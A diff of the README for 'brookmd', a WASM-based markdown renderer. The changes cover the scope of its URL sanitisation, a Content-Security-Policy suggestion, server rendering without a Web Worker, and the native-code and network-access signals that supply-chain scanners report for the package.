+renderer that takes `urlTransform`, `<BrookMarkdownStatic>` included.
+
+**What it does not cover:**
+
+- **`renderToString`** and `parseToBlocks`, which take no `urlTransform`.
+- **`unsafeHtml`.** URLs can hide in other places there: `<iframe srcdoc>`, an SVG
+  `<animate>`, `<meta>` refresh, a form's `action`, scripts, CSS.
+- **The raw `html` string** given to a component override, and anything you fetch yourself.
+- **Mermaid diagrams**, whose links and images are drawn by Mermaid.
+- **Links that are clicked**, unless you set `links`. The user still decides, see
+  [`onLinkClick`](#intercepting-link-clicks--onlinkclick).
+
+So send a Content-Security-Policy as well. `img-src` stops the request in the browser
+whatever produced the markup:
+
+```http
+Content-Security-Policy: img-src 'self' data: https://cdn.example.com
+```
 
 ### Un-blocking a scheme — `allowSchemes`
 
@@ -2133,21 +2346,21 @@ CI (which installs every framework as a devDependency for cross-framework tests)
 If you prefer surgical handling, ignore the specific transitive packages instead
 (e.g. `@SocketSecurity ignore seroval@<version>`).
 
-**brookmd is browser-oriented (Web Worker + WASM).** The default path runs the
-WASM parser inside a Web Worker — ideal for browsers and modern Node
-(`worker_threads`), but **not** intended for non-browser or older environments
-that lack Workers/WASM. If you need a worker-free, synchronous path (Node SSR /
-React Server Components), use **`brookmd/server`** — it loads the same WASM
-synchronously off disk and renders to a string without spawning a worker.
+**WASM is required everywhere; a Web Worker is not.** The default path parses in a Web
+Worker. Without one, the same parser runs on the current thread. To render finished
+markdown on a server, use **`brookmd/server`**, which is synchronous after one
+`await initBrook()`.
 
 **First-party signals a scanner will (correctly) show.** These describe brookmd
 itself and are kept *visible* rather than silenced:
 
 - **Native code (`hasNativeCode`).** The first-party `dist/wasm/brook_md_core_bg.wasm`
-  (~180 KB) is built from the Rust source in this repo and runs inside a sandboxed
-  Web Worker (browser) or Node worker thread. It is reproducible from source, not a
+  is built from the Rust source in this repo and runs in WebAssembly's sandbox. The same
+  bytes are in the package twice more, base64-encoded, for pages and servers that cannot
+  load the file: `dist/wasm/brook_md_core_inline.js` and `dist/standalone.js`. It is reproducible from source, not a
   vendored third-party binary.
-- **Network access (`networkAccess`).** Only `<brook-markdown src="URL">` (the URL
+- **Network access (`networkAccess`).** brookmd's own code makes two kinds of request:
+  `<brook-markdown src="URL">` (the URL
   *you* supply) and the wasm-bindgen glue loading the co-located `.wasm` via
   `fetch(new URL("…_bg.wasm", import.meta.url))` — which bundlers resolve to a
   local build artifact. No telemetry, no analytics, no first-party remote
@@ -2283,7 +2496,7 @@ two prop contracts](#custom-components--overrides).
 │              microtask, calls WASM   │
 └──┬──── ffi ───────────────────────────┘
    ▼
-┌── Rust → WASM (~170 KB after opt) ────┐
+┌── Rust → WASM ────────────────────────┐
 │  StreamParser:                        │
 │    buffer: append-only                │
 │    committed_offset                   │
